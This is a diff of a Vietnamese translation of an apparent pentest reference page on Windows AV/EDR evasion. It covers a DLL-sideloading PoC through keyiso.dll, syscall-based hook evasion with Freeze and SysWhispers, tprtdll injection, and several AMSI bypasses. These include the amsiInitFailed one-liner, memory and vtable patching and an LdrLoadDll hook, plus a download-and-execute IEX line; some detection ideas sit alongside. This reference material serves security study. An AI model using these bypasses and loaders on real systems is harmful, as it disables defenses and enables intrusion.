+Điều này tạo ra một phương thức sideloading gián tiếp: tìm một DLL đã ký có hàm được chuyển tiếp đến tên mô-đun không phải KnownDLL, rồi đặt DLL đã ký đó cùng thư mục với một DLL do kẻ tấn công kiểm soát, có tên trùng khớp chính xác với mô-đun đích được chuyển tiếp. Khi bản xuất chuyển tiếp được gọi, bộ nạp phân giải lệnh chuyển tiếp và tải DLL của bạn từ cùng thư mục, thực thi DllMain của DLL đó.<sup>[[13]](#references)</sup>
 
 Ví dụ được quan sát trên Windows 11:
 
@@ -195,14 +195,14 @@ Ví dụ được quan sát trên Windows 11:
 keyiso.dll KeyIsoSetAuditingInterface -> NCRYPTPROV.SetAuditingInterface
 ```
 
-`NCRYPTPROV.dll` không phải là KnownDLL, nên nó được phân giải theo thứ tự tìm kiếm thông thường.
+`NCRYPTPROV.dll` không phải KnownDLL, nên được phân giải theo thứ tự tìm kiếm thông thường.
 
-PoC (sao chép-dán):
-1) Sao chép DLL hệ thống đã ký vào một thư mục có thể ghi
+PoC (sao chép và dán):
+1) Sao chép DLL hệ thống đã ký vào một thư mục có quyền ghi
 ```
 copy C:\Windows\System32\keyiso.dll C:\test\
 ```
-2) Đặt một `NCRYPTPROV.dll` độc hại trong cùng thư mục. Chỉ cần một `DllMain` tối giản để thực thi mã; bạn không cần triển khai hàm được chuyển tiếp để kích hoạt `DllMain`.
+2) Đặt một `NCRYPTPROV.dll` độc hại vào cùng thư mục. Chỉ cần một DllMain tối thiểu là đủ để thực thi mã; bạn không cần triển khai hàm được chuyển tiếp để kích hoạt DllMain.
 ```c
 // x64: x86_64-w64-mingw32-gcc -shared -o NCRYPTPROV.dll ncryptprov.c
 #include <windows.h>
@@ -214,34 +214,34 @@ BOOL WINAPI DllMain(HINSTANCE hinst, DWORD reason, LPVOID reserved){
     return TRUE;
 }
 ```
-3) Kích hoạt chuyển tiếp bằng một LOLBin đã được ký:
+3) Kích hoạt forward bằng một LOLBin đã ký:
 ```
 rundll32.exe C:\test\keyiso.dll, KeyIsoSetAuditingInterface
 ```
 
 Hành vi quan sát được:
-- rundll32 (đã ký) tải `keyiso.dll` side-by-side (đã ký)
-- Khi phân giải `KeyIsoSetAuditingInterface`, loader lần theo forward đến `NCRYPTPROV.SetAuditingInterface`
-- Sau đó, loader tải `NCRYPTPROV.dll` từ `C:\test` và thực thi `DllMain` của nó
-- Nếu `SetAuditingInterface` chưa được triển khai, bạn sẽ gặp lỗi "missing API" chỉ sau khi `DllMain` đã chạy
+- rundll32 (đã ký) tải side-by-side `keyiso.dll` (đã ký)
+- Khi phân giải `KeyIsoSetAuditingInterface`, trình tải đi theo forward đến `NCRYPTPROV.SetAuditingInterface`
+- Sau đó, trình tải tải `NCRYPTPROV.dll` từ `C:\test` và thực thi `DllMain` của nó
+- Nếu `SetAuditingInterface` chưa được triển khai, bạn sẽ chỉ nhận được lỗi "API bị thiếu" sau khi `DllMain` đã chạy
 
 Mẹo săn tìm:
-- Tập trung vào các export được forward mà module đích không phải là KnownDLL. Danh sách KnownDLL nằm trong `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs`.
-- Bạn có thể liệt kê các export được forward bằng các công cụ như:
+- Tập trung vào các export được forward mà mô-đun đích không phải là KnownDLL. Danh sách KnownDLL nằm tại `HKLM\SYSTEM\CurrentControlSet\Control\Session Manager\KnownDLLs`.
+- Bạn có thể liệt kê các export được forward bằng những công cụ như:
 ```
 dumpbin /exports C:\Windows\System32\keyiso.dll
 # forwarders appear with a forwarder string e.g., NCRYPTPROV.SetAuditingInterface
 ```
-- Xem danh sách forwarder của Windows 11 để tìm các ứng viên: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
+- Xem danh mục forwarder của Windows 11 để tìm các ứng viên: https://hexacorn.com/d/apis_fwd.txt<sup>[[14]](#references)</sup>
 
 Ý tưởng phát hiện/phòng thủ:
-- Theo dõi LOLBins (ví dụ: rundll32.exe) tải các DLL đã ký từ đường dẫn không thuộc hệ thống, sau đó tải các DLL không thuộc KnownDLLs có cùng tên cơ sở từ thư mục đó
-- Cảnh báo về các chuỗi tiến trình/module như: `rundll32.exe` → `keyiso.dll` không thuộc hệ thống → `NCRYPTPROV.dll` trong các đường dẫn mà người dùng có thể ghi
-- Thực thi các chính sách toàn vẹn mã (WDAC/AppLocker) và cấm quyền ghi+thực thi trong các thư mục ứng dụng
+- Theo dõi các LOLBin (ví dụ: rundll32.exe) tải DLL đã ký từ các đường dẫn không thuộc hệ thống, sau đó tải các DLL không phải KnownDLL có cùng tên cơ sở từ thư mục đó
+- Cảnh báo về các chuỗi tiến trình/mô-đun như: `rundll32.exe` → `keyiso.dll` không thuộc hệ thống → `NCRYPTPROV.dll` trong các đường dẫn mà người dùng có quyền ghi
+- Thực thi các chính sách toàn vẹn mã (WDAC/AppLocker) và ngăn quyền ghi+thực thi trong các thư mục ứng dụng
 
-## [**Freeze**](https://github.com/optiv/Freeze)
+## <span class="translation-source-anchor" id="freeze"></span>[**Đóng băng**](https://github.com/optiv/Freeze)
 
-`Freeze là bộ công cụ payload dùng để bypass EDR bằng tiến trình bị tạm dừng, direct syscalls và các phương thức thực thi thay thế`
+`Freeze is a payload toolkit for bypassing EDRs using suspended processes, direct syscalls, and alternative execution methods`
 
 Bạn có thể dùng Freeze để tải và thực thi shellcode một cách kín đáo.
 
@@ -255,24 +255,24 @@ Git clone the Freeze repo and build it (git clone https://github.com/optiv/Freez
 <figure><img src="../images/freeze_demo_hacktricks.gif" alt=""><figcaption></figcaption></figure>
 
 > [!TIP]
-> Evasion chỉ là trò chơi mèo vờn chuột; thứ hoạt động hôm nay có thể bị phát hiện vào ngày mai. Vì vậy, đừng bao giờ chỉ dựa vào một công cụ; nếu có thể, hãy thử kết hợp nhiều kỹ thuật evasion.
+> Lẩn tránh chỉ là trò mèo vờn chuột: thứ hiệu quả hôm nay có thể bị phát hiện vào ngày mai, vì vậy đừng bao giờ chỉ dựa vào một công cụ; nếu có thể, hãy thử kết hợp nhiều kỹ thuật lẩn tránh.
 
-## Direct/Indirect Syscalls & SSN Resolution (SysWhispers4)
+## <span class="translation-source-anchor" id="directindirect-syscalls--ssn-resolution-syswhispers4"></span>Syscall trực tiếp/gián tiếp và phân giải SSN (SysWhispers4)
 
-EDR thường đặt **user-mode inline hooks** lên các syscall stub của `ntdll.dll`. Để vượt qua những hook đó, bạn có thể tạo các syscall stub **direct** hoặc **indirect** để nạp **SSN** (System Service Number) phù hợp và chuyển sang kernel mode mà không thực thi entrypoint export đã bị hook.<sup>[[32]](#references)</sup>
+EDR thường đặt **hook inline ở chế độ người dùng** trên các syscall stub của `ntdll.dll`. Để vượt qua các hook đó, bạn có thể tạo syscall stub **trực tiếp** hoặc **gián tiếp** để nạp đúng **SSN** (Số dịch vụ hệ thống) và chuyển sang chế độ nhân mà không thực thi điểm vào export đã bị hook.<sup>[[32]](#references)</sup>
 
 **Các tùy chọn gọi:**
-- **Direct (embedded)**: phát ra lệnh `syscall`/`sysenter`/`SVC #0` trong stub được tạo (không chạm đến export của `ntdll`).
-- **Indirect**: nhảy vào một gadget `syscall` có sẵn bên trong `ntdll` để quá trình chuyển sang kernel trông như bắt nguồn từ `ntdll` (hữu ích cho việc né tránh heuristic); **randomized indirect** chọn một gadget từ một nhóm cho mỗi lần gọi.
-- **Egg-hunt**: tránh nhúng chuỗi opcode tĩnh `0F 05` trên đĩa; tìm một chuỗi syscall tại runtime.
+- **Trực tiếp (nhúng)**: phát lệnh `syscall`/`sysenter`/`SVC #0` trong stub được tạo (không gọi đến export của `ntdll`).
+- **Gián tiếp**: nhảy vào một gadget `syscall` hiện có bên trong `ntdll` để lần chuyển sang nhân có vẻ bắt nguồn từ `ntdll` (hữu ích cho việc né tránh bằng heuristic); **gián tiếp ngẫu nhiên hóa** chọn một gadget từ nhóm cho mỗi lần gọi.
+- **Dò tìm egg**: tránh nhúng chuỗi opcode tĩnh `0F 05` trên đĩa; phân giải một chuỗi syscall trong thời gian chạy.
 
-**Các chiến lược phân giải SSN chống hook:**
-- **FreshyCalls (VA sort)**: suy ra SSN bằng cách sắp xếp các syscall stub theo địa chỉ ảo thay vì đọc byte của stub.
-- **SyscallsFromDisk**: ánh xạ một `\KnownDlls\ntdll.dll` sạch, đọc SSN từ `.text` của nó, rồi hủy ánh xạ (vượt qua mọi hook trong bộ nhớ).
-- **RecycledGate**: kết hợp suy luận SSN theo thứ tự VA với việc xác thực opcode khi stub còn sạch; nếu bị hook thì chuyển sang suy luận theo VA.
-- **HW Breakpoint**: đặt DR0 trên lệnh `syscall` và dùng VEH để lấy SSN từ `EAX` tại runtime mà không cần phân tích byte đã bị hook.
+**Chiến lược phân giải SSN chống hook:**
+- **FreshyCalls (sắp xếp theo VA)**: suy luận SSN bằng cách sắp xếp các syscall stub theo địa chỉ ảo thay vì đọc byte của stub.
+- **SyscallsFromDisk**: ánh xạ một `\KnownDlls\ntdll.dll` sạch, đọc SSN từ `.text` của tệp đó, rồi hủy ánh xạ (vượt qua mọi hook trong bộ nhớ).
+- **RecycledGate**: kết hợp suy luận SSN theo thứ tự VA với xác thực opcode khi stub sạch; nếu bị hook thì chuyển sang suy luận theo VA.
+- **Điểm ngắt phần cứng**: đặt DR0 tại lệnh `syscall` và dùng VEH để lấy SSN từ `EAX` trong lúc chạy, không cần phân tích byte đã bị hook.
 
-Ví dụ cách dùng SysWhispers4:
+Ví dụ sử dụng SysWhispers4:
 ```bash
 # Indirect syscalls + hook-resistant resolution
 python syswhispers.py --preset injection --method indirect --resolve recycled
@@ -284,65 +284,65 @@ python syswhispers.py --preset injection --method indirect --resolve from_disk -
 python syswhispers.py --functions NtAllocateVirtualMemory,NtCreateThreadEx --resolve hw_breakpoint
 ```
 
-Khi phân tích các syscall export x64 sạch trong `ntdll` để tìm SSN, hãy chấp nhận cả `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) lẫn cùng chuỗi đó khi có tiền tố `F3 0F 1E FA` (`endbr64`). Trường hợp sau là một stub có tiền tố CET: parser giả định SSN luôn nằm ở một offset cố định sẽ bỏ sót nó. Nếu khởi tạo indirect-syscall thất bại và loader chuyển sang dùng `GetProcAddress`, các lệnh gọi thông qua những export này có thể lại gặp user-mode hook.<sup>[[54]](#references)</sup>
+Khi phân tích các syscall export x64 sạch trong `ntdll` để tìm SSN, hãy chấp nhận cả `4C 8B D1 B8` (`mov r10, rcx; mov eax, imm32`) lẫn chuỗi tương tự có thêm tiền tố `F3 0F 1E FA` (`endbr64`). Trường hợp sau là stub có tiền tố CET: trình phân tích giả định SSN luôn nằm ở một độ lệch cố định sẽ không nhận diện được nó. Nếu quá trình khởi tạo syscall gián tiếp thất bại và loader chuyển sang dùng `GetProcAddress`, các lệnh gọi thông qua những export đó có thể lại gặp hook ở chế độ người dùng.<sup>[[54]](#references)</sup>
 
-### Các syscall export thay thế trong `tprtdll.dll`
+### <span class="translation-source-anchor" id="alternate-syscall-exports-in-tprtdlldll"></span>Các syscall export thay thế trong `tprtdll.dll`
 
-Dự án cho biết `tprtdll.dll` là một DLL được Microsoft ký, có mặt trong `C:\Windows\System32\` trên Windows 11 build 26100 trở lên. DLL này có các địa chỉ code riêng biệt so với `ntdll.dll`, vì vậy hook chỉ patch syscall entrypoint trong `ntdll` sẽ không patch stub `tprtdll` tương ứng. Khác với các phương pháp phân giải SSN ở trên, cách tiếp cận này nạp `tprtdll.dll` rồi gọi trực tiếp một export `Nt*` hoặc `Zw*` có sẵn thông qua `GetProcAddress`. Hãy kiểm tra DLL và các export cần thiết có tồn tại hay không, đồng thời sử dụng đúng prototype của hàm NT.<sup>[[55]](#references)</sup>
+Dự án cho biết `tprtdll.dll` là DLL do Microsoft ký, có mặt trong `C:\Windows\System32\` trên Windows 11 bản dựng 26100 trở lên. Tệp này có các địa chỉ mã riêng biệt với `ntdll.dll`, vì vậy hook chỉ vá điểm vào syscall trong `ntdll` sẽ không vá stub tương ứng trong `tprtdll`. Khác với các phương pháp phân giải SSN ở trên, cách này tải `tprtdll.dll` và gọi trực tiếp một export `Nt*` hoặc `Zw*` khả dụng thông qua `GetProcAddress`. Hãy kiểm tra DLL và các export cần thiết có tồn tại hay không, đồng thời sử dụng nguyên mẫu hàm NT phù hợp.<sup>[[55]](#references)</sup>
 
-PoC self-injection dùng `tprtdll!NtAllocateVirtualMemoryEx` để cấp phát bộ nhớ RW, sao chép byte bằng `memcpy`, đổi vùng nhớ thành RX bằng `tprtdll!ZwProtectVirtualMemory` và tạo thread bằng `tprtdll!RtlCreateUserThread`.<sup>[[56]](#references)</sup> Biến thể cross-process cần một process handle tới process đích mà có thể truy cập được, đồng thời dùng `WriteProcessMemory` để sao chép dữ liệu.<sup>[[57]](#references)</sup> Danh mục export của dự án không có `NtOpenProcess`, `NtWriteVirtualMemory` và `NtCreateThreadEx`, vì vậy không phải mọi thao tác injection đều có thể dùng export thay thế.<sup>[[55]](#references)</sup>
+PoC tự tiêm dùng `tprtdll!NtAllocateVirtualMemoryEx` để cấp phát bộ nhớ RW, sao chép byte bằng `memcpy`, chuyển vùng nhớ thành RX bằng `tprtdll!ZwProtectVirtualMemory`, và tạo một luồng bằng `tprtdll!RtlCreateUserThread`.<sup>[[56]](#references)</sup> Biến thể liên tiến trình cần một handle tiến trình đích có thể truy cập và dùng `WriteProcessMemory` để sao chép.<sup>[[57]](#references)</sup> Danh mục export của dự án không có `NtOpenProcess`, `NtWriteVirtualMemory` và `NtCreateThreadEx`, vì vậy không phải mọi thao tác tiêm đều có thể dùng export thay thế.<sup>[[55]](#references)</sup>
 
-PoC không chứng minh rằng `RtlCreateUserThread` là một direct syscall stub, hay các lời gọi nội bộ của nó tránh được hook trong `ntdll` chỉ vì export được phân giải từ `tprtdll`.<sup>[[56]](#references)</sup> Ví dụ cross-process cũng nhúng các địa chỉ `WinExec` và `ExitThread` được phân giải trong injector; các địa chỉ đó phải hợp lệ trong process đích thì payload của ví dụ mới hoạt động.<sup>[[57]](#references)</sup>
+PoC không chứng minh rằng `RtlCreateUserThread` là một syscall stub trực tiếp hoặc các lệnh gọi nội bộ của nó tránh được hook `ntdll` chỉ vì export được phân giải từ `tprtdll`.<sup>[[56]](#references)</sup> Ví dụ liên tiến trình cũng nhúng địa chỉ `WinExec` và `ExitThread` được phân giải trong tiến trình tiêm; các địa chỉ đó phải hợp lệ trong tiến trình đích thì payload của ví dụ mới hoạt động.<sup>[[57]](#references)</sup>
 
-Cách này chỉ bypass các hook giới hạn trong những export `ntdll` tương ứng; nó không che giấu syscall khỏi hoạt động giám sát ở cấp kernel.<sup>[[55]](#references)</sup> Để xem một phương thức injection không dùng remote write và không tạo thread mới, xem [Thread Name-Calling and Waiting Thread Hijacking](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
+Cách này chỉ vượt qua các hook giới hạn ở những export `ntdll` tương ứng; nó không che giấu syscall khỏi hoạt động giám sát ở cấp kernel.<sup>[[55]](#references)</sup> Để xem một phương thức tiêm khác tránh ghi từ xa và tạo luồng mới, hãy xem [Chiếm quyền luồng đang chờ bằng cách gọi tên luồng](windows-process-injection-thread-name-calling-waiting-thread-hijacking.md).
 
-## AMSI (Giao diện Quét Chống Phần mềm độc hại)
+## <span class="translation-source-anchor" id="amsi-anti-malware-scan-interface"></span>AMSI (Giao diện quét chống phần mềm độc hại)
 
-AMSI được tạo ra để ngăn chặn "[fileless malware](https://en.wikipedia.org/wiki/Fileless_malware)". Ban đầu, AV chỉ có khả năng quét **các file trên ổ đĩa**, vì vậy nếu bạn có thể thực thi payload **trực tiếp trong bộ nhớ**, AV sẽ không thể làm gì để ngăn chặn, do không có đủ khả năng quan sát.
+AMSI được tạo ra để ngăn chặn "[phần mềm độc hại không cần tệp](https://en.wikipedia.org/wiki/Fileless_malware)". Ban đầu, các chương trình diệt vi-rút chỉ có thể quét **các tệp trên đĩa**, vì vậy nếu bạn có thể thực thi payload **trực tiếp trong bộ nhớ**, chương trình diệt vi-rút sẽ không thể làm gì để ngăn chặn vì không có đủ khả năng quan sát.
 
-Tính năng AMSI được tích hợp vào các thành phần Windows sau:
+Tính năng AMSI được tích hợp vào các thành phần Windows sau.
 
-- User Account Control, hay UAC (nâng quyền khi cài đặt EXE, COM, MSI hoặc ActiveX)
-- PowerShell (script, sử dụng tương tác và đánh giá code động)
+- Kiểm soát Tài khoản Người dùng (UAC) (nâng quyền khi cài đặt EXE, COM, MSI hoặc ActiveX)
+- PowerShell (tập lệnh, sử dụng tương tác và đánh giá mã động)
 - Windows Script Host (wscript.exe và cscript.exe)
 - JavaScript và VBScript
-- Macro Office VBA
+- Macro VBA trong Office
 
-Tính năng này cho phép các giải pháp antivirus kiểm tra hành vi của script bằng cách hiển thị nội dung script ở dạng không mã hóa và không làm rối.
+Tính năng này cho phép các giải pháp chống vi-rút kiểm tra hành vi của tập lệnh bằng cách hiển thị nội dung tập lệnh ở dạng không được mã hóa và không bị làm rối.
 
 Chạy `IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/PowerShellMafia/PowerSploit/master/Recon/PowerView.ps1')` sẽ tạo cảnh báo sau trong Windows Defender.
 
 <figure><img src="../images/image (1135).png" alt=""><figcaption></figcaption></figure>
 
-Hãy chú ý cách nó thêm tiền tố `amsi:` rồi đến đường dẫn của executable đã chạy script; trong trường hợp này là powershell.exe.
+Hãy lưu ý cách chương trình thêm tiền tố `amsi:`, sau đó là đường dẫn đến tệp thực thi chạy tập lệnh; trong trường hợp này là powershell.exe
 
-Chúng ta không ghi file nào xuống ổ đĩa, nhưng vẫn bị phát hiện trong bộ nhớ do AMSI.
+Chúng tôi không thả bất kỳ tệp nào xuống ổ đĩa, nhưng vẫn bị phát hiện trong bộ nhớ do AMSI.
 
-Ngoài ra, kể từ **.NET 4.8**, code C# cũng được chạy qua AMSI. Điều này thậm chí còn ảnh hưởng đến `Assembly.Load(byte[])` khi dùng để tải và thực thi trong bộ nhớ. Vì vậy, nếu muốn né AMSI khi thực thi trong bộ nhớ, nên dùng các phiên bản .NET cũ hơn (chẳng hạn 4.7.2 trở xuống).
+Hơn nữa, bắt đầu từ **.NET 4.8**, mã C# cũng được chạy qua AMSI. Điều này thậm chí còn ảnh hưởng đến việc dùng `Assembly.Load(byte[])` để tải mã thực thi trong bộ nhớ. Đó là lý do nên dùng các phiên bản .NET thấp hơn (như 4.7.2 trở xuống) để thực thi trong bộ nhớ nếu bạn muốn né tránh AMSI.
 
 Có một vài cách để vượt qua AMSI:
 
-- **Làm rối code**
+- **Làm rối mã**
 
-Vì AMSI chủ yếu hoạt động dựa trên phát hiện tĩnh, nên sửa đổi các script bạn định tải có thể là một cách tốt để né phát hiện.
+Vì AMSI chủ yếu dựa vào phát hiện tĩnh, nên việc sửa đổi các tập lệnh bạn định tải có thể là một cách hữu hiệu để né tránh phát hiện.
 
-Tuy nhiên, AMSI có khả năng gỡ rối script ngay cả khi script có nhiều lớp làm rối, vì vậy tùy vào cách thực hiện, làm rối code có thể là một lựa chọn không tốt. Điều này khiến việc né phát hiện không hề đơn giản. Dù vậy, đôi khi bạn chỉ cần đổi tên một vài biến là được; điều này tùy thuộc vào mức độ một nội dung đã bị gắn cờ.
+Tuy nhiên, AMSI có khả năng khử làm rối các tập lệnh ngay cả khi chúng có nhiều lớp, vì vậy làm rối mã có thể không phải lựa chọn tốt, tùy thuộc vào cách thực hiện. Điều này khiến việc né tránh không hề đơn giản. Tuy vậy, đôi khi bạn chỉ cần đổi tên một vài biến là ổn; điều này phụ thuộc vào mức độ một nội dung nào đó đã bị gắn cờ.
 
-- **AMSI Bypass**
+- **Vượt qua AMSI**
 
-Vì AMSI được triển khai bằng cách nạp một DLL vào process powershell (cũng như cscript.exe, wscript.exe, v.v.), nên có thể dễ dàng can thiệp vào nó ngay cả khi đang chạy với quyền người dùng không đặc quyền. Do lỗi trong cách triển khai AMSI này, các nhà nghiên cứu đã tìm ra nhiều cách để né quá trình quét AMSI.
+Vì AMSI được triển khai bằng cách tải một DLL vào tiến trình powershell (cũng như cscript.exe, wscript.exe, v.v.), nên có thể dễ dàng can thiệp vào nó ngay cả khi chạy với tư cách người dùng không có đặc quyền. Do lỗ hổng này trong cách triển khai AMSI, các nhà nghiên cứu đã tìm ra nhiều cách để né tránh hoạt động quét của AMSI.
 
-**Buộc phát sinh lỗi**
+**Buộc xảy ra lỗi**
 
-Buộc quá trình khởi tạo AMSI thất bại (`amsiInitFailed`) sẽ khiến process hiện tại không thực hiện quét. Cách này ban đầu được [Matt Graeber](https://twitter.com/mattifestation) tiết lộ và Microsoft đã phát triển một signature để ngăn việc sử dụng rộng rãi hơn.
+Buộc quá trình khởi tạo AMSI thất bại (amsiInitFailed) sẽ khiến tiến trình hiện tại không khởi chạy hoạt động quét nào. Cách này ban đầu được tiết lộ bởi [Matt Graeber](https://twitter.com/mattifestation), và Microsoft đã phát triển một chữ ký để ngăn việc sử dụng rộng rãi hơn.
 
 ```bash
 [Ref].Assembly.GetType('System.Management.Automation.AmsiUtils').GetField('amsiInitFailed','NonPublic,Static').SetValue($null,$true)
 ```
 
-Chỉ cần một dòng powershell code là đủ để khiến AMSI không thể hoạt động trong tiến trình powershell hiện tại. Tất nhiên, chính dòng này đã bị AMSI phát hiện, nên cần chỉnh sửa một chút để sử dụng kỹ thuật này.
+Chỉ cần một dòng mã powershell là đủ để khiến AMSI không thể sử dụng trong tiến trình powershell hiện tại. Tất nhiên, chính dòng lệnh này đã bị AMSI gắn cờ, nên cần sửa đổi một chút mới có thể dùng kỹ thuật này.
 
-Đây là một AMSI bypass đã được chỉnh sửa mà tôi lấy từ [Github Gist](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db).
+Đây là một cách vượt qua AMSI đã chỉnh sửa mà tôi lấy từ [đoạn mã Github Gist này](https://gist.github.com/r00t-3xp10it/a0c6a368769eec3d3255d4814802b5db).
 
 ```bash
 Try{#Ams1 bypass technic nº 2
@@ -358,28 +358,28 @@ Try{#Ams1 bypass technic nº 2
    }Catch{Throw $_}
 ```
 
-Hãy nhớ rằng nội dung này có thể sẽ bị gắn cờ sau khi bài viết được đăng, vì vậy bạn không nên đăng bất kỳ đoạn code nào nếu mục tiêu là tránh bị phát hiện.
+Hãy nhớ rằng có lẽ cách này sẽ bị gắn cờ sau khi bài viết này được đăng, vì vậy bạn không nên công bố mã nếu mục tiêu của mình là tránh bị phát hiện.
 
-**Memory Patching**
+**Vá bộ nhớ**
 
-Kỹ thuật này ban đầu được [@RastaMouse](https://twitter.com/_RastaMouse/) phát hiện. Kỹ thuật này tìm địa chỉ của hàm "AmsiScanBuffer" trong amsi.dll (chịu trách nhiệm quét dữ liệu đầu vào do người dùng cung cấp), rồi ghi đè hàm bằng các lệnh khiến hàm trả về mã E_INVALIDARG. Nhờ vậy, kết quả quét thực tế sẽ trả về 0, được hiểu là kết quả sạch.
+Kỹ thuật này ban đầu được phát hiện bởi [@RastaMouse](https://twitter.com/_RastaMouse/), và bao gồm việc tìm địa chỉ của hàm "AmsiScanBuffer" trong amsi.dll (chịu trách nhiệm quét đầu vào do người dùng cung cấp) rồi ghi đè hàm đó bằng các lệnh để trả về mã E_INVALIDARG; bằng cách này, kết quả quét thực tế sẽ trả về 0, được diễn giải là kết quả sạch.
 
 > [!TIP]
-> Hãy đọc [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) để xem giải thích chi tiết hơn.
+> Vui lòng đọc [https://rastamouse.me/memory-patching-amsi-bypass/](https://rastamouse.me/memory-patching-amsi-bypass/) để xem giải thích chi tiết hơn.
 
-Còn có nhiều kỹ thuật khác dùng để bypass AMSI bằng powershell. Hãy xem [**trang này**](basic-powershell-for-pentesters/index.html#amsi-bypass) và [**repo này**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) để tìm hiểu thêm.
+Ngoài ra còn nhiều kỹ thuật khác được dùng để vượt qua AMSI bằng PowerShell; hãy xem [**trang này**](basic-powershell-for-pentesters/index.html#amsi-bypass) và [**kho lưu trữ này**](https://github.com/S3cur3Th1sSh1t/Amsi-Bypass-Powershell) để tìm hiểu thêm.
 
-### Chuyển hướng con trỏ quét AMSI COM thay vì patch `AmsiScanBuffer`
+### <span class="translation-source-anchor" id="amsi-com-scan-pointer-redirection-instead-of-amsiscanbuffer-patching"></span>Chuyển hướng con trỏ quét AMSI COM thay vì vá `AmsiScanBuffer`
 
-Một phương thức bypass chỉ tác động trong tiến trình, không đụng đến entry point `AmsiScanBuffer`. Trong loader .NET 64-bit được báo cáo, một đối tượng AMSI COM được tạo từ CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec`; `Marshal.GetIUnknownForObject()` trả về con trỏ interface, và slot vtable tại offset `0x18` được dùng làm đích gọi hàm quét. Loader patch một con trỏ native của `Console.Clear()` bằng một stub x64 ngắn, đổi mục vtable đó thành stub thông qua `VirtualProtect()`, rồi khôi phục quyền bảo vệ trang ban đầu. Yêu cầu tiên quyết là con trỏ 64-bit và bố cục COM như dự kiến; đây không phải offset dùng chung cho mọi interface AMSI hay mọi bản build. Các giai đoạn được quan sát trước đó là [nạp sidecar AppDomainManager đã ký](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) và [deserialization RESX](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml).<sup>[[51]](#references)</sup>
+Một cách vượt qua khác chỉ tác động trong phạm vi tiến trình, không sửa đổi điểm vào `AmsiScanBuffer`. Trong trình tải .NET 64 bit được báo cáo, một đối tượng AMSI COM được tạo từ CLSID `fdb00e52-a214-4aa1-8fba-4357bb0072ec`; `Marshal.GetIUnknownForObject()` trả về con trỏ giao diện, và khe vtable tại độ lệch `0x18` được dùng làm đích gọi hàm quét. Trình tải vá con trỏ gốc của `Console.Clear()` bằng một đoạn mã x64 ngắn, đổi mục vtable đó sang đoạn mã dưới `VirtualProtect()`, rồi khôi phục quyền bảo vệ trang ban đầu. Độ rộng con trỏ 64 bit và bố cục COM dự kiến đều là điều kiện tiên quyết; đây không phải độ lệch dùng chung cho mọi giao diện AMSI hoặc bản dựng tùy ý. Các giai đoạn được quan sát trước đó là [tải sidecar AppDomainManager đã ký](windows-local-privilege-escalation/dll-hijacking/#signed-appdomainmanager-type-as-a-configuration-file-gadget) và [giải tuần tự hóa RESX](../pentesting-web/deserialization/basic-.net-deserialization-objectdataprovider-gadgets-expandedwrapper-and-json.net.md#resx-resource-parsing-to-binaryformatter-and-xaml).<sup>[[51]](#references)</sup>
 
-Các byte stub được quan sát là `41 C7 00 01 00 00 00 33 C0 C3`: chúng ghi **1** vào con trỏ kết quả trong `r8` và trả về **0** trong `eax`. Vì vậy, khẳng định được báo cáo rằng kết quả quét là `AMSI_RESULT_CLEAN` (0) đã đánh đồng giá trị trả về `S_OK` với enum đầu ra. Theo thứ tự `AMSI_RESULT` được tài liệu hóa, kết quả **1** là `AMSI_RESULT_NOT_DETECTED`; giá trị này vẫn thấp hơn ngưỡng phát hiện.<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
+Các byte đoạn mã được quan sát là `41 C7 00 01 00 00 00 33 C0 C3`: chúng ghi **1** vào con trỏ kết quả trong `r8` và trả về **0** trong `eax`. Vì vậy, tuyên bố được báo cáo rằng kết quả quét là `AMSI_RESULT_CLEAN` (0) đã đánh đồng giá trị trả về `S_OK` với enum đầu ra. Theo thứ tự `AMSI_RESULT` được tài liệu hóa, kết quả **1** là `AMSI_RESULT_NOT_DETECTED`; giá trị này vẫn thấp hơn ngưỡng phát hiện.<sup>[[51]](#references)[[52]](#references)[[53]](#references)</sup>
 
-### Chặn AMSI bằng cách ngăn amsi.dll được nạp (hook LdrLoadDll)
+### <span class="translation-source-anchor" id="blocking-amsi-by-preventing-amsidll-load-ldrloaddll-hook"></span>Chặn AMSI bằng cách ngăn amsi.dll tải (hook LdrLoadDll)
 
-AMSI chỉ được khởi tạo sau khi `amsi.dll` được nạp vào tiến trình hiện tại. Một phương thức bypass mạnh, không phụ thuộc ngôn ngữ, là đặt hook user-mode lên `ntdll!LdrLoadDll` để trả về lỗi khi module được yêu cầu là `amsi.dll`. Kết quả là AMSI không bao giờ được nạp và tiến trình đó sẽ không thực hiện quét nào.<sup>[[23]](#references)</sup>
+AMSI chỉ được khởi tạo sau khi `amsi.dll` được tải vào tiến trình hiện tại. Một cách vượt qua mạnh mẽ, không phụ thuộc ngôn ngữ, là đặt hook ở chế độ người dùng trên `ntdll!LdrLoadDll` để trả về lỗi khi mô-đun được yêu cầu là `amsi.dll`. Kết quả là AMSI không bao giờ được tải và tiến trình đó không thực hiện lượt quét nào.<sup>[[23]](#references)</sup>
 
-Phác thảo cách triển khai (pseudocode C/C++ x64):
+Phác thảo cách triển khai (mã giả C/C++ x64):
 ```c
 #include <windows.h>
 #include <winternl.h>
@@ -406,150 +406,150 @@ void InstallHook(){
 }
 ```
 Ghi chú
-- Hoạt động với PowerShell, WScript/CScript và các custom loader (bất cứ thứ gì nếu không sẽ tải AMSI).
-- Kết hợp với việc truyền script qua stdin (`PowerShell.exe -NoProfile -NonInteractive -Command -`) để tránh các dấu vết lệnh dài.
-- Đã được sử dụng bởi các loader chạy thông qua LOLBins (ví dụ: `regsvr32` gọi `DllRegisterServer`).
+- Hoạt động với PowerShell, WScript/CScript và các trình tải tùy chỉnh (mọi thứ vốn sẽ tải AMSI).
+- Kết hợp với việc đưa tập lệnh qua stdin (`PowerShell.exe -NoProfile -NonInteractive -Command -`) để tránh dấu vết lộ rõ từ dòng lệnh dài.
